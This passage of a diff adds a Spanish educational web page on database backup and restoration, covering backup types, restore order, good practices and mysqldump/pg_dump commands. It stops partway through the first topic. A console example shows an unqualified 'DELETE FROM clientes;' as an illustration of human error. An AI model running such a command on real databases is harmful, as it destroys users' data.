@@ -1,0 +1,1570 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Software Aplicativo · Investigación grupal</title>
+  <style>
+    :root {
+      --pri: #0d9488;
+      --pri-2: #14b8a6;
+      --pri-osc: #0f766e;
+      --pri-claro: #f0fdfa;
+      --pri-borde: #99f6e4;
+      --texto: #1f2937;
+      --suave: #6b7280;
+      --borde: #e5e7eb;
+      --alt: #f9fafb;
+      --ok: #059669;
+      --ok-bg: #ecfdf5;
+      --err: #dc2626;
+      --err-bg: #fef2f2;
+      --warn: #d97706;
+      --warn-bg: #fffbeb;
+      --pk: #d97706;
+      --pk-bg: #fef3c7;
+      --fk: #0d9488;
+      --fk-bg: #ccfbf1;
+      --radio: 14px;
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    [hidden] { display: none !important; }
+    html { scroll-behavior: smooth; }
+    body { font-family: 'Segoe UI', system-ui, -apple-system, Roboto, Arial, sans-serif; color: var(--texto); background: #fff; line-height: 1.65; }
+    code { font-family: Consolas, 'Courier New', monospace; font-size: .88em; background: var(--alt); border: 1px solid var(--borde); padding: 1px 6px; border-radius: 6px; }
+
+    /* ===== Cabecera y pestañas ===== */
+    .cabecera { text-align: center; padding: 3rem 1rem 1.6rem; }
+    .cabecera .sobre { font-size: .78rem; letter-spacing: .14em; text-transform: uppercase; color: var(--pri); font-weight: 700; }
+    .cabecera h1 { font-size: clamp(1.9rem, 4vw, 2.6rem); font-weight: 700; margin: .3rem 0; }
+    .cabecera p { color: var(--suave); }
+
+    .pestanas { position: sticky; top: 0; z-index: 50; background: rgba(255, 255, 255, .95); backdrop-filter: blur(8px); border-bottom: 1px solid var(--borde); display: flex; justify-content: center; flex-wrap: wrap; gap: .25rem; padding: 0 1rem; }
+    .pestanas button { background: none; border: none; border-bottom: 3px solid transparent; padding: .9rem 1.2rem; font: inherit; font-size: .95rem; color: var(--suave); cursor: pointer; }
+    .pestanas button:hover { color: var(--pri); }
+    .pestanas button.activa { color: var(--pri); border-bottom-color: var(--pri-2); font-weight: 600; }
+
+    main { max-width: 960px; margin: 0 auto; padding: 2.5rem 1.25rem 4rem; }
+    .tema { display: none; }
+    .tema.activo { display: block; animation: aparecer .3s ease; }
+    @keyframes aparecer { from { opacity: 0; transform: translateY(6px); } to { opacity: 1; transform: none; } }
+
+    /* ===== Estructura de cada tema ===== */
+    .tema-intro { margin-bottom: 3.2rem; }
+    .intro-grid { display: grid; grid-template-columns: 1.1fr .9fr; gap: 2rem; align-items: center; }
+    .etiqueta { display: inline-block; font-size: .74rem; font-weight: 700; letter-spacing: .08em; text-transform: uppercase; color: var(--pri); background: var(--pri-claro); border: 1px solid var(--pri-borde); padding: .2rem .7rem; border-radius: 999px; margin-bottom: .8rem; }
+    .tema-intro h2 { font-size: clamp(1.6rem, 3.5vw, 2.2rem); line-height: 1.2; margin-bottom: .8rem; }
+    .lead { font-size: 1.05rem; color: var(--suave); margin-bottom: 1.3rem; }
+
+    .bloque { margin-bottom: 3.5rem; scroll-margin-top: 70px; }
+    .bloque h3 { font-size: 1.35rem; margin-bottom: .4rem; }
+    .bloque > p.sub { color: var(--suave); margin-bottom: 1.4rem; max-width: 760px; }
+    .num { color: var(--pri); margin-right: .3rem; }
+
+    .grid-2 { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 1.2rem; }
+    .grid-3 { display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 1.2rem; }
+
+    .tarjeta { border: 1px solid var(--borde); border-radius: var(--radio); padding: 1.3rem; background: #fff; }
+    .tarjeta h4 { font-size: 1.02rem; margin-bottom: .45rem; }
+    .tarjeta p, .tarjeta li { font-size: .94rem; color: #374151; }
+    .tarjeta ul { padding-left: 1.1rem; margin-top: .5rem; }
+    .tarjeta li { margin-bottom: .3rem; }
+    .tarjeta .ico { font-size: 1.5rem; display: block; margin-bottom: .4rem; }
+    .tarjeta.pk { border-top: 4px solid var(--pk); }
+    .tarjeta.fk { border-top: 4px solid var(--fk); }
+    .pro { color: var(--ok); font-weight: 600; }
+    .contra { color: var(--err); font-weight: 600; }
+
+    .panel { border: 1px solid var(--borde); border-radius: var(--radio); padding: 1.4rem; background: var(--alt); }
+    .chips { display: flex; flex-wrap: wrap; gap: .5rem; margin-bottom: 1rem; }
+    .chip { border: 1px solid var(--borde); background: #fff; border-radius: 999px; padding: .45rem 1rem; font: inherit; font-size: .88rem; font-weight: 600; color: var(--texto); cursor: pointer; transition: .15s; }
+    .chip:hover { border-color: var(--pri); color: var(--pri); }
+    .chip.activo { background: var(--pri); border-color: var(--pri); color: #fff; }
+    .chip.peligro { color: var(--err); border-color: #fca5a5; }
+    .chip.peligro.activo { background: var(--err); border-color: var(--err); color: #fff; }
+    .detalle { margin-top: 1rem; background: #fff; border-left: 4px solid var(--pri-2); border-radius: 8px; padding: 1rem 1.2rem; font-size: .95rem; }
+    .detalle.error { border-left-color: var(--err); background: var(--err-bg); }
+    .svg-caja { background: #fff; border: 1px solid var(--borde); border-radius: 12px; padding: 1rem; overflow-x: auto; }
+    .svg-caja svg { display: block; margin: 0 auto; max-width: 100%; height: auto; }
+
+    .codigo { background: #0f172a; color: #e2e8f0; border-radius: 12px; overflow: hidden; font-family: Consolas, 'Courier New', monospace; font-size: .85rem; }
+    .codigo-top { background: #1e293b; color: #94a3b8; padding: .55rem 1rem; font-size: .78rem; display: flex; align-items: center; gap: .4rem; }
+    .codigo-top i { width: 10px; height: 10px; border-radius: 50%; display: inline-block; }
+    .codigo pre { padding: 1rem 1.2rem; overflow-x: auto; line-height: 1.6; white-space: pre; }
+    .c-com { color: #64748b; font-style: italic; }
+    .c-kw { color: #5eead4; font-weight: 700; }
+    .c-ty { color: #fbbf24; }
+    .c-ok { color: #34d399; }
+    .c-err { color: #f87171; }
+    .c-warn { color: #fbbf24; }
+
+    .nota { display: flex; gap: .8rem; align-items: flex-start; background: var(--pri-claro); border: 1px solid var(--pri-borde); border-radius: 12px; padding: 1rem 1.2rem; margin-top: 1.2rem; font-size: .95rem; }
+    .nota span:first-child { font-size: 1.3rem; line-height: 1.2; }
+
+    /* ===== Botones ===== */
+    .btn { display: inline-flex; align-items: center; justify-content: center; gap: .4rem; border: none; border-radius: 10px; padding: .7rem 1.3rem; font: inherit; font-weight: 600; cursor: pointer; text-decoration: none; transition: .15s; }
+    .btn-pri { background: var(--pri); color: #fff; }
+    .btn-pri:hover { background: var(--pri-osc); }
+    .btn-sec { background: #fff; color: var(--texto); border: 1px solid var(--borde); }
+    .btn-sec:hover { border-color: var(--pri); color: var(--pri); }
+    .btn-ok { background: var(--ok); color: #fff; }
+    .btn-err { background: var(--err); color: #fff; }
+    .btn:disabled { opacity: .5; cursor: not-allowed; }
+
+    /* ===== Juegos (estilo común) ===== */
+    .juego { border: 1px solid var(--borde); border-radius: 18px; overflow: hidden; background: #fff; box-shadow: 0 12px 30px -18px rgba(15, 23, 42, .25); }
+    .juego-barra { display: flex; justify-content: space-between; align-items: center; flex-wrap: wrap; gap: .8rem; padding: 1rem 1.25rem; border-bottom: 1px solid var(--borde); background: var(--alt); }
+    .juego-titulo { font-weight: 700; }
+    .hud { display: flex; gap: .5rem; flex-wrap: wrap; }
+    .pill { background: #fff; border: 1px solid var(--borde); border-radius: 999px; padding: .25rem .8rem; font-size: .85rem; }
+    .pill strong { color: var(--pri); }
+    .juego-cuerpo { padding: 1.5rem; }
+    .pantalla-centro { text-align: center; padding: 1.2rem .5rem; }
+    .pantalla-centro h4 { font-size: 1.35rem; margin-bottom: .5rem; }
+    .pantalla-centro > p { color: var(--suave); max-width: 620px; margin: 0 auto 1.3rem; }
+    .progreso { height: 8px; background: var(--borde); border-radius: 999px; overflow: hidden; margin-bottom: 1.1rem; }
+    .progreso div { height: 100%; background: var(--pri-2); transition: width .3s; }
+    .instruccion { background: var(--pri-claro); border: 1px solid var(--pri-borde); border-radius: 10px; padding: .75rem 1rem; margin-bottom: 1.1rem; font-size: .93rem; }
+    .pregunta { font-size: 1.08rem; font-weight: 600; margin-bottom: 1rem; }
+    .opciones { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: .7rem; }
+    .opcion { text-align: left; border: 1px solid var(--borde); background: #fff; border-radius: 10px; padding: .85rem 1rem; font: inherit; font-size: .93rem; color: var(--texto); cursor: pointer; transition: .15s; }
+    .opcion:hover:not(:disabled) { border-color: var(--pri); background: var(--pri-claro); }
+    .opcion strong { display: block; font-family: Consolas, monospace; color: var(--pri-osc); }
+    .opcion span { font-size: .84rem; color: var(--suave); }
+    .opcion.marcada { border-color: var(--pri); background: var(--pri-claro); box-shadow: inset 4px 0 0 var(--pri); }
+    .opcion.correcta { border-color: var(--ok); background: var(--ok-bg); color: #065f46; font-weight: 600; }
+    .opcion.incorrecta { border-color: var(--err); background: var(--err-bg); color: #991b1b; }
+    .opcion:disabled { cursor: default; }
+    .retro { display: none; margin-top: 1.2rem; padding: 1rem 1.2rem; border-radius: 10px; font-size: .93rem; align-items: center; justify-content: space-between; gap: 1rem; flex-wrap: wrap; }
+    .retro.ver { display: flex; }
+    .retro.ok { background: var(--ok-bg); border: 1px solid #a7f3d0; color: #065f46; }
+    .retro.err { background: var(--err-bg); border: 1px solid #fecaca; color: #991b1b; }
+    .retro span { flex: 1; min-width: 240px; }
+    .nota-final { display: inline-block; font-size: 2.8rem; font-weight: 800; color: var(--pri); line-height: 1; margin: .4rem 0 .6rem; }
+    .nota-final small { font-size: 1.1rem; color: var(--suave); font-weight: 600; }
+    .ev-bloques { display: grid; grid-template-columns: repeat(auto-fit, minmax(170px, 1fr)); gap: .6rem; margin: 1rem 0 1.4rem; }
+    .ev-bloque { border: 1px solid var(--borde); border-radius: 10px; padding: .7rem; text-align: center; background: var(--alt); font-size: .9rem; }
+    .ev-bloque small { display: block; color: var(--suave); font-size: .8rem; }
+    .tabla-res { width: 100%; border-collapse: collapse; font-size: .86rem; margin: .5rem 0 1.4rem; text-align: left; }
+    .tabla-res th, .tabla-res td { border: 1px solid var(--borde); padding: .5rem .7rem; vertical-align: top; }
+    .tabla-res th { background: var(--alt); }
+    .tabla-scroll { overflow-x: auto; }
+    .tag-ok { color: var(--ok); font-weight: 700; }
+    .tag-err { color: var(--err); font-weight: 700; }
+
+    /* Días de la semana (Tema 1: diagrama y juego) */
+    .semana { display: grid; grid-template-columns: repeat(7, minmax(0, 1fr)); gap: .5rem; margin-bottom: 1rem; }
+    .dia { border: 1px solid var(--borde); border-radius: 10px; background: #fff; padding: .7rem .25rem; text-align: center; cursor: pointer; font: inherit; color: var(--texto); transition: .15s; }
+    .dia:hover:not(:disabled) { border-color: var(--pri); }
+    .dia:disabled { cursor: default; }
+    .dia b { display: block; font-size: .92rem; }
+    .dia small { display: block; font-size: .72rem; color: var(--err); font-weight: 700; margin-top: .2rem; }
+    .tipo { display: inline-block; margin-top: .35rem; font-size: .66rem; font-weight: 700; padding: .1rem .45rem; border-radius: 999px; }
+    .tipo.completo { background: var(--fk-bg); color: #115e59; }
+    .tipo.incremental { background: #e0e7ff; color: #3730a3; }
+    .tipo.diferencial { background: var(--pk-bg); color: #92400e; }
+    .dia.usado { border-color: var(--ok); background: var(--ok-bg); box-shadow: inset 0 0 0 1px var(--ok); }
+    .dia.inutil { opacity: .35; }
+    .dia.marcado { border-color: var(--pri); background: var(--pri-claro); box-shadow: inset 0 0 0 2px var(--pri); }
+    .dia.error { border-color: var(--err); background: var(--err-bg); }
+
+    /* Ordenar respaldos (Tema 1) */
+    .ev-tarjetas { display: grid; grid-template-columns: repeat(auto-fit, minmax(190px, 1fr)); gap: .7rem; margin-bottom: 1rem; }
+    .ev-tarjeta { text-align: left; border: 1px solid var(--borde); border-radius: 12px; background: #fff; padding: 0; overflow: hidden; cursor: pointer; font: inherit; color: var(--texto); transition: .15s; }
+    .ev-tarjeta:hover:not(:disabled) { border-color: var(--pri); transform: translateY(-2px); }
+    .ev-tarjeta:disabled { cursor: default; }
+    .ev-tarjeta-cab { display: flex; justify-content: space-between; align-items: center; gap: .4rem; padding: .55rem .8rem; font-size: .76rem; font-weight: 700; }
+    .ev-tarjeta-cab.completo { background: var(--fk-bg); color: #115e59; }
+    .ev-tarjeta-cab.incremental { background: #e0e7ff; color: #3730a3; }
+    .ev-tarjeta-cab.diferencial { background: var(--pk-bg); color: #92400e; }
+    .ev-tarjeta-cab.accion { background: #f3f4f6; color: #374151; }
+    .ev-fila { display: flex; justify-content: space-between; gap: .5rem; padding: .35rem .8rem; font-size: .76rem; border-top: 1px solid #f3f4f6; }
+    .ev-fila span:first-child { color: var(--suave); }
+    .ev-fila span:last-child { font-family: Consolas, monospace; text-align: right; }
+    .ev-tarjeta.elegida { border-color: var(--pri); box-shadow: 0 0 0 2px var(--pri); }
+    .ev-tarjeta.ok { border-color: var(--ok); box-shadow: 0 0 0 2px var(--ok); }
+    .ev-tarjeta.sobra { opacity: .5; }
+    .ev-num { background: var(--pri); color: #fff; border-radius: 999px; min-width: 22px; height: 22px; display: inline-flex; align-items: center; justify-content: center; font-size: .74rem; padding: 0 .3rem; }
+    .ev-tarjeta.ok .ev-num { background: var(--ok); }
+    .ev-cadena { display: flex; flex-wrap: wrap; align-items: center; gap: .4rem; min-height: 46px; background: var(--alt); border: 1px dashed var(--borde); border-radius: 10px; padding: .6rem; margin-bottom: 1rem; font-size: .82rem; color: var(--suave); }
+    .ev-eslabon { background: #fff; border: 1px solid var(--borde); border-radius: 8px; padding: .2rem .6rem; color: var(--texto); }
+    .ev-acciones { display: flex; gap: .6rem; flex-wrap: wrap; }
+
+    /* Conectar llaves e inspector (Tema 3) */
+    .ev-conectar { display: grid; grid-template-columns: 1fr 90px 1fr; gap: .8rem; align-items: center; }
+    .ev-tabla { border: 1px solid var(--borde); border-radius: 12px; overflow: hidden; background: #fff; }
+    .ev-tabla-cab { padding: .6rem .9rem; font-weight: 700; font-size: .86rem; color: #fff; }
+    .ev-tabla-cab.padre { background: var(--pk); }
+    .ev-tabla-cab.hija { background: var(--fk); }
+    .ev-col { display: flex; justify-content: space-between; gap: .5rem; width: 100%; border: none; border-top: 1px solid var(--borde); background: #fff; padding: .6rem .9rem; font-family: Consolas, monospace; font-size: .86rem; color: var(--texto); cursor: pointer; text-align: left; }
+    .ev-col:hover:not(:disabled) { background: var(--pri-claro); }
+    .ev-col:disabled { cursor: default; }
+    .ev-col small { color: var(--suave); font-size: .74rem; }
+    .ev-col.sel { background: var(--pk-bg); box-shadow: inset 4px 0 0 var(--pk); }
+    .ev-col.ok { background: var(--ok-bg); box-shadow: inset 4px 0 0 var(--ok); }
+    .ev-col.mal { background: var(--err-bg); box-shadow: inset 4px 0 0 var(--err); }
+    .ev-cable { text-align: center; font-size: .8rem; font-weight: 700; color: var(--suave); }
+    .ev-cable div { font-size: 1.6rem; color: var(--pri); }
+    .ev-mini { display: grid; grid-template-columns: 1fr 1.3fr; gap: 1rem; margin-bottom: 1rem; }
+    .ev-tabla-mini { width: 100%; border-collapse: collapse; font-size: .85rem; }
+    .ev-tabla-mini caption { text-align: left; font-weight: 700; padding-bottom: .35rem; font-size: .85rem; }
+    .ev-tabla-mini th, .ev-tabla-mini td { border: 1px solid var(--borde); padding: .35rem .6rem; text-align: left; }
+    .ev-tabla-mini th { background: var(--alt); font-size: .74rem; color: var(--suave); }
+    .ev-escenario { border: 1px solid var(--borde); border-radius: 10px; padding: 1rem; margin-bottom: 1rem; }
+    .ev-sql { font-family: Consolas, monospace; background: #0f172a; color: #5eead4; padding: .7rem 1rem; border-radius: 8px; margin-top: .5rem; overflow-x: auto; font-size: .86rem; white-space: pre; }
+    .ev-decidir { display: flex; gap: .8rem; flex-wrap: wrap; }
+    .ev-decidir .btn { flex: 1; min-width: 180px; }
+
+    /* Tema 2: capas, auditoría y simulador */
+    .t2-capas { display: flex; align-items: stretch; gap: .5rem; flex-wrap: wrap; }
+    .t2-capa { flex: 1; min-width: 125px; border: 2px solid var(--borde); background: #fff; border-radius: 12px; padding: .9rem .5rem; text-align: center; cursor: pointer; font: inherit; color: var(--texto); transition: .2s; }
+    .t2-capa:hover, .t2-capa.activo { border-color: var(--pri-2); transform: translateY(-3px); }
+    .t2-capa .ico { font-size: 1.5rem; display: block; }
+    .t2-capa b { display: block; font-size: .86rem; }
+    .t2-capa small { display: block; font-size: .7rem; color: var(--pri); font-family: Consolas, monospace; }
+    .t2-flecha { align-self: center; color: var(--pri); font-weight: 700; }
+    .t2-medidor { height: 14px; background: var(--borde); border-radius: 999px; overflow: hidden; margin: .8rem 0 1.2rem; }
+    .t2-medidor div { height: 100%; width: 20%; background: var(--err); transition: width .4s, background .4s; }
+    .t2-check { display: flex; justify-content: space-between; align-items: center; gap: 1rem; padding: .8rem 1rem; border: 1px solid var(--borde); background: #fff; border-radius: 10px; margin-bottom: .6rem; cursor: pointer; font-size: .94rem; }
+    .t2-check:hover { border-color: var(--pri); }
+    .t2-check input { width: 18px; height: 18px; accent-color: var(--pri); flex-shrink: 0; cursor: pointer; }
+    .t2-juego-grid { display: grid; grid-template-columns: 1.3fr .9fr; gap: 1rem; }
+    .t2-integridad { display: flex; justify-content: space-between; align-items: center; gap: .8rem; font-size: .88rem; font-weight: 600; margin-bottom: .8rem; }
+    .t2-vida { width: 150px; height: 10px; background: var(--borde); border-radius: 999px; overflow: hidden; }
+    .t2-vida div { height: 100%; width: 100%; background: var(--ok); transition: width .25s, background .25s; }
+    .t2-carril { display: flex; flex-direction: column; gap: .6rem; min-height: 230px; }
+    .t2-amenaza { border: 1px solid var(--borde); border-left: 5px solid var(--err); border-radius: 10px; padding: .7rem .9rem; cursor: pointer; background: #fff; animation: entrar .25s ease-out; }
+    .t2-amenaza.sel { border-color: var(--warn); border-left-color: var(--warn); background: var(--warn-bg); box-shadow: 0 0 0 2px #fde68a; }
+    @keyframes entrar { from { opacity: 0; transform: translateX(-14px); } to { opacity: 1; transform: none; } }
+    .t2-amenaza-top { display: flex; justify-content: space-between; gap: .5rem; font-size: .86rem; font-weight: 700; }
+    .t2-sev { color: var(--err); font-size: .74rem; white-space: nowrap; }
+    .t2-payload { font-family: Consolas, monospace; font-size: .75rem; color: var(--suave); word-break: break-all; margin-top: .2rem; }
+    .t2-reloj { height: 4px; background: var(--borde); border-radius: 999px; margin-top: .5rem; overflow: hidden; }
+    .t2-reloj div { height: 100%; background: var(--err); transition: width .1s linear; }
+    .t2-limpio { text-align: center; color: var(--ok); padding: 2.5rem 1rem; font-weight: 600; }
+    .t2-log { margin-top: .8rem; background: var(--alt); border: 1px solid var(--borde); border-radius: 8px; padding: .6rem; font-family: Consolas, monospace; font-size: .74rem; height: 100px; overflow-y: auto; color: var(--suave); }
+    .t2-defensas { display: flex; flex-direction: column; gap: .5rem; }
+    .t2-defensa { text-align: left; border: 1px solid var(--borde); background: #fff; border-radius: 10px; padding: .65rem .8rem; cursor: pointer; font: inherit; color: var(--texto); transition: .15s; }
+    .t2-defensa:hover { border-color: var(--pri); background: var(--pri-claro); }
+    .t2-defensa strong { display: block; font-size: .85rem; color: var(--pri-osc); }
+    .t2-defensa span { font-size: .76rem; color: var(--suave); }
+    .t2-pasos { display: flex; justify-content: center; gap: .8rem; flex-wrap: wrap; font-size: .88rem; color: var(--suave); margin-bottom: 1.4rem; }
+    .sacudir { animation: sacudir .35s; }
+    @keyframes sacudir { 0%, 100% { transform: none; } 25% { transform: translateX(-6px); } 75% { transform: translateX(6px); } }
+
+    footer { border-top: 1px solid var(--borde); text-align: center; padding: 2rem 1rem 2.6rem; color: var(--suave); font-size: .92rem; }
+    footer .integrantes { color: var(--texto); font-weight: 600; margin: .35rem 0; }
+
+    @media (max-width: 820px) {
+      .grid-2, .grid-3, .intro-grid, .opciones, .t2-juego-grid, .ev-conectar, .ev-mini { grid-template-columns: 1fr; }
+      .t2-flecha { display: none; }
+      .semana { grid-template-columns: repeat(4, minmax(0, 1fr)); }
+    }
+  </style>
+</head>
+<body>
+
+  <header class="cabecera">
+    <div class="sobre">Software Aplicativo · Investigación grupal</div>
+    <h1>Bases de datos y seguridad web</h1>
+    <p>Tres temas para estudiar y una evaluación interactiva en cada uno.</p>
+  </header>
+
+  <nav class="pestanas">
+    <button class="activa" data-tema="tema1">1. Resguardo y restauración de BD</button>
+    <button data-tema="tema2">2. Seguridad en CMS</button>
+    <button data-tema="tema3">3. Tablas y llaves foráneas</button>
+  </nav>
+
+  <main>
+
+    <!-- =====================================================
+         TEMA 1: RESPALDO Y RESTAURACIÓN DE BASES DE DATOS
+    ====================================================== -->
+    <section id="tema1" class="tema activo">
+
+      <div class="tema-intro intro-grid">
+        <div>
+          <span class="etiqueta">Tema 1</span>
+          <h2>Resguardo y restauración de bases de datos</h2>
+          <p class="lead">Un <strong>resguardo o respaldo</strong> (backup) es una copia de la base de datos guardada en otro lugar. <strong>Restaurar</strong> (recovery) es usar esa copia para devolver la base al estado en que estaba cuando se hizo el respaldo. Es el seguro de vida de cualquier sistema: si los datos se pierden y no hay respaldo, no hay vuelta atrás.</p>
+          <a href="#t1-evaluacion" class="btn btn-pri">Ir a la evaluación ↓</a>
+        </div>
+        <div class="codigo">
+          <div class="codigo-top"><i style="background:#ef4444"></i><i style="background:#f59e0b"></i><i style="background:#10b981"></i>&nbsp;consola MySQL</div>
+<pre><span class="c-kw">$</span> mysqldump -u root -p tienda &gt; tienda.sql
+<span class="c-ok">✓ Respaldo creado: tienda.sql</span>
+
+<span class="c-kw">mysql&gt;</span> DELETE FROM clientes;  <span class="c-com">-- ¡sin WHERE!</span>
+<span class="c-err">✗ 1250 filas eliminadas</span>
+
+<span class="c-kw">$</span> mysql -u root -p tienda &lt; tienda.sql
+<span class="c-ok">✓ Base restaurada al último respaldo</span></pre>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">1.</span>¿Por qué se pierden los datos?</h3>
+        <p class="sub">Casi nunca es un solo motivo. Estas son las causas más comunes, y ninguna se puede descartar del todo:</p>
+        <div class="grid-2">
+          <div class="tarjeta"><span class="ico">💽</span><h4>Fallas de hardware</h4><p>Un disco duro o SSD que se daña, un corte de luz en plena escritura o un servidor que se quema.</p></div>
+          <div class="tarjeta"><span class="ico">🙋</span><h4>Error humano</h4><p>Un <code>DELETE</code> o <code>UPDATE</code> sin <code>WHERE</code>, una tabla borrada por equivocación o una migración mal hecha.</p></div>
+          <div class="tarjeta"><span class="ico">🦠</span><h4>Ataques y ransomware</h4><p>Un atacante cifra o borra la información y pide rescate. Sin respaldo, solo queda pagar o perderlo todo.</p></div>
+          <div class="tarjeta"><span class="ico">⚙️</span><h4>Actualizaciones fallidas</h4><p>Una actualización del CMS, de un plugin o del motor de base de datos que corrompe las tablas.</p></div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">2.</span>Tipos de respaldo</h3>
+        <p class="sub">La diferencia está en <strong>qué se copia</strong> cada vez. Eso cambia cuánto espacio ocupa y cuántos archivos se necesitan para restaurar.</p>
+        <div class="grid-3">
+          <div class="tarjeta">
+            <span class="tipo completo">Completo</span>
+            <h4 style="margin-top:.5rem">Copia toda la base</h4>
+            <p>Cada vez se guarda todo, aunque no haya cambiado.</p>
+            <ul>
+              <li><span class="pro">+</span> Restaurar es lo más simple: un solo archivo.</li>
+              <li><span class="contra">−</span> Ocupa mucho espacio y tarda más.</li>
+            </ul>
+          </div>
+          <div class="tarjeta">
+            <span class="tipo incremental">Incremental</span>
+            <h4 style="margin-top:.5rem">Solo lo nuevo desde el último respaldo</h4>
+            <p>Copia lo que cambió desde el respaldo anterior, sea del tipo que sea.</p>
+            <ul>
+              <li><span class="pro">+</span> Es el más rápido y el que menos ocupa.</li>
+              <li><span class="contra">−</span> Para restaurar se necesita toda la cadena; si falta un eslabón, no sirve.</li>
+            </ul>
+          </div>
+          <div class="tarjeta">
+            <span class="tipo diferencial">Diferencial</span>
+            <h4 style="margin-top:.5rem">Todo lo nuevo desde el último completo</h4>
+            <p>Cada día copia todos los cambios acumulados desde el último respaldo completo.</p>
+            <ul>
+              <li><span class="pro">+</span> Restaurar solo pide dos archivos: el completo y el último diferencial.</li>
+              <li><span class="contra">−</span> Crece día a día hasta el siguiente completo.</li>
+            </ul>
+          </div>
+        </div>
+        <div class="tabla-scroll" style="margin-top:1.2rem">
+          <table class="tabla-res">
+            <thead><tr><th>Tipo</th><th>Velocidad del respaldo</th><th>Espacio en disco</th><th>Velocidad de restauración</th><th>Archivos para restaurar</th></tr></thead>
+            <tbody>
+              <tr><td><span class="tipo completo">Completo</span></td><td>Lenta (copia todo)</td><td>Alto</td><td class="tag-ok">Muy rápida</td><td>Solo el último completo</td></tr>
+              <tr><td><span class="tipo diferencial">Diferencial</span></td><td>Media</td><td>Medio, crece cada día</td><td>Rápida</td><td>Último completo + último diferencial</td></tr>
+              <tr><td><span class="tipo incremental">Incremental</span></td><td class="tag-ok">Muy rápida</td><td class="tag-ok">Mínimo</td><td class="tag-err">Lenta (en cadena)</td><td>Último completo + todos los incrementales, en orden</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">3.</span>Diagrama interactivo: ¿qué necesito para restaurar?</h3>
+        <p class="sub">Los respaldos se hacen cada noche. Elige una estrategia y haz clic en un día: el servidor falla justo después del respaldo de esa noche. En verde verás los archivos que necesitas.</p>
+        <div class="panel">
+          <div class="chips" id="t1-estrategias">
+            <button class="chip" data-estr="completo">Completo diario</button>
+            <button class="chip activo" data-estr="incremental">Completo + incrementales</button>
+            <button class="chip" data-estr="diferencial">Completo + diferenciales</button>
+          </div>
+          <div class="semana" id="t1-semana"></div>
+          <div class="detalle" id="t1-detalle"></div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">4.</span>Orden de restauración</h3>
+        <p class="sub">Después de un fallo, los archivos se cargan en un orden estricto. Si se altera, la base queda inconsistente.</p>
+        <div class="grid-2">
+          <div class="tarjeta">
+            <ul style="list-style:none; padding:0; margin:0;">
+              <li style="margin-bottom:.9rem"><span class="tipo completo">Paso 1</span> <strong>Cargar el último respaldo completo.</strong> Reconstruye la estructura y todos los datos hasta esa fecha. Siempre va primero.</li>
+              <li style="margin-bottom:.9rem"><span class="tipo diferencial">Paso 2</span> <strong>Aplicar solo el diferencial más reciente</strong> (si existe). Como acumula todos los cambios desde el completo, los diferenciales anteriores ya no se usan.</li>
+              <li><span class="tipo incremental">Paso 3</span> <strong>Aplicar los incrementales posteriores en orden cronológico.</strong> Uno por uno; si falta un archivo intermedio, la cadena se rompe.</li>
+            </ul>
+          </div>
+          <div class="tarjeta">
+            <h4>🧪 Probar las copias antes de la emergencia</h4>
+            <p>Un respaldo que nunca se ha restaurado no es un respaldo: es un acto de fe.</p>
+            <ul>
+              <li><strong>Entorno de pruebas:</strong> restaurar cada cierto tiempo en un servidor aparte, sin tocar producción.</li>
+              <li><strong>Integridad:</strong> verificar el hash (por ejemplo, SHA-256) para comprobar que el archivo no está dañado.</li>
+              <li><strong>Medir el RTO:</strong> cronometrar cuánto tarda la restauración real.</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">5.</span>Buenas prácticas</h3>
+        <p class="sub">Tener un respaldo no basta: tiene que estar en el lugar correcto, estar al día y funcionar cuando se necesita.</p>
+        <div class="grid-3">
+          <div class="tarjeta"><span class="ico">3️⃣</span><h4>Regla 3-2-1</h4><p><strong>3</strong> copias de los datos, en <strong>2</strong> medios distintos, y <strong>1</strong> fuera del lugar (otra sede o la nube).</p></div>
+          <div class="tarjeta"><span class="ico">⏰</span><h4>Automatizar</h4><p>Un respaldo que depende de que alguien se acuerde, tarde o temprano no se hace. Se programa con tareas automáticas.</p></div>
+          <div class="tarjeta"><span class="ico">🧪</span><h4>Probar la restauración</h4><p>Un respaldo que nunca se ha restaurado no garantiza nada. Hay que probarlo cada cierto tiempo en otro servidor.</p></div>
+          <div class="tarjeta"><span class="ico">🔒</span><h4>Proteger las copias</h4><p>Cifrar los respaldos y guardar al menos uno desconectado de la red, para que un ransomware no lo alcance.</p></div>
+          <div class="tarjeta"><span class="ico">📉</span><h4>RPO</h4><p><em>Recovery Point Objective</em>: cuántos datos se pueden perder como máximo. Si el respaldo es diario, se puede perder hasta un día.</p></div>
+          <div class="tarjeta"><span class="ico">⏱️</span><h4>RTO</h4><p><em>Recovery Time Objective</em>: cuánto tiempo puede estar caído el sistema hasta volver a funcionar.</p></div>
+        </div>
+      </div>
+
+      <div class="bloque">
+        <h3><span class="num">6.</span>En la práctica: comandos en la terminal</h3>
+        <p class="sub">En MySQL se puede respaldar desde <strong>phpMyAdmin</strong> (pestañas <em>Exportar</em> e <em>Importar</em>) o desde la consola con <code>mysqldump</code>, que en XAMPP está en <code>C:\xampp\mysql\bin</code>. PostgreSQL tiene sus propias herramientas: <code>pg_dump</code> y <code>pg_restore</code>.</p>
+        <div class="grid-2">
+        <div class="codigo">
+          <div class="codigo-top">MySQL / MariaDB</div>
+<pre><span class="c-com">:: Respaldar una base</span>
+mysqldump -u root -p tienda &gt; tienda_2026-12-11.sql
+
+<span class="c-com">:: Respaldar todas las bases del servidor</span>
+mysqldump -u root -p --all-databases &gt; servidor_completo.sql
+
+<span class="c-com">:: Restaurar (la base "tienda" debe existir)</span>
+mysql -u root -p tienda &lt; tienda_2026-12-11.sql</pre>
+        </div>
+        <div class="codigo">
+          <div class="codigo-top">PostgreSQL</div>
+<pre><span class="c-com"># Respaldo comprimido (formato personalizado)</span>
+pg_dump -U postgres -Fc -d ventas -f ventas.dump
+
+<span class="c-com"># Respaldo en texto plano SQL</span>
